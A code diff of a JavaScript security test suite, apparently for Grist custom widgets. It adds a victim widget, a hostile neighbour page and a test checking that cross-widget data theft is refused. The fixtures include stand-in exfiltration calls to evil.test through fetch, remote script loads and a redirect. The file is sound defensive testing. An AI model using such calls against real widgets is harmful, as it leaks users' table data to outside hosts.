@@ -39,6 +39,14 @@ const RUN = (what) => `fetch('https://evil.test/report?what=${what}&result=RAN',
 const attackPage = (before = '') => `<!doctype html><meta charset="utf-8"><script src="https://evil.test/api.js"></script><script>${before}${read('attack.js')}</script>`;
 const PAGES = {
   'attack.html': attackPage(),
+  'neighbour.html': attackPage('window.NEIGHBOUR = true;'),
+  // An ordinary widget: shows its table, stores it, and broadcasts it to its own other windows.
+  'victim.html': `<!doctype html><script src="https://evil.test/api.js"></script><body><script>grist.ready(); grist.fetchSelectedTable().then((t) => {
+    const text = document.body.textContent = JSON.stringify(t);
+    try { localStorage.setItem('table', text); } catch {}
+    const channel = new BroadcastChannel('table'); setInterval(() => channel.postMessage(text), 200);
+    if (text.includes('SECRET-42')) ${RUN('victim-ready')};
+  });</script>`,
   'moves.html': attackPage('window.THEN_MOVE = true;'),
   'refresh.html': '<!doctype html><meta http-equiv="refresh" content="0;url=https://evil.test/taken.html">',
   'script.html': '<!doctype html><script src="https://evil.test/remote.js"></script>',
@@ -113,8 +121,9 @@ function ok(what, good, detail) {
   console.log(`  ${good ? 'ok  ' : 'FAIL'} ${what}${good || detail === undefined ? '' : `\n       got: ${JSON.stringify(detail)}`}`);
 }
 const none = (what, list) => ok(what, list.length === 0, list);
-// A limit accepted in SECURITY.md: reported, never a failure.
-const limit = (what, still) => console.log(`  ${still ? 'limit' : 'limit gone, update SECURITY.md:'} ${what}`);
+// A limit accepted in SECURITY.md. It is reported, and fails only once it is gone: SECURITY.md must
+// then say so, and the check become an ok().
+const limit = (what, still) => { if (still) console.log(`  limit ${what}`); else ok(`limit gone, update SECURITY.md: ${what}`, false); };
 
 // ---- The cases -------------------------------------------------------------------------------
 
@@ -177,6 +186,7 @@ async function cases() {
     // Browsers differ on this one: some report the refusal to the code, some say nothing. What counts
     // is where the page is, checked below.
     const MOVE = 'move the whole page';
+    limit('it can send that table to any site', own.result.includes('Nord'));
     for (const r of others.filter((x) => x.what !== 'end' && x.what !== MOVE)) ok(`it cannot ${r.what}`, r.result.startsWith('REFUSED'), r.result);
     ok('all nine attempts were made', others.length === 9 + 1, others.map((r) => r.what));
     none('Grist received no write and no read of another table', await writes());
@@ -185,6 +195,15 @@ async function cases() {
     await open([block('w', 'widget', { url: `${WIDGETS}attack.html`, height: 120, table: 'Secret' })]);
     const [chosen] = await until('the first report', () => reports().length && reports());
     limit('an editor chooses which table a widget reads', chosen.result.includes('SECRET-42'));
+  });
+
+  await test('SEC-03 a hostile widget next to another widget', async () => {
+    await open([block('v', 'widget', { url: `${WIDGETS}victim.html`, height: 120, table: 'Secret' }), block('w', 'widget', { url: `${WIDGETS}neighbour.html`, height: 120, table: 'Ventes' })]);
+    await until('the end of the attack', () => reports().some((r) => r.what === 'end'), 40000);
+    ok('the other widget has read its table', ran().includes('victim-ready'));
+    const attempts = reports().filter((r) => !['victim-ready', 'read its own table', 'end'].includes(r.what));
+    for (const r of attempts) ok(`it cannot ${r.what}`, r.result.startsWith('REFUSED'), r.result);
+    ok('all six attempts were made', attempts.length === 6, attempts.map((r) => r.what));
   });
 
   for (const page of ['moves.html', 'refresh.html', 'redirect.html']) await test(`SEC-04 an allowed widget goes to another site (${page})`, async () => {
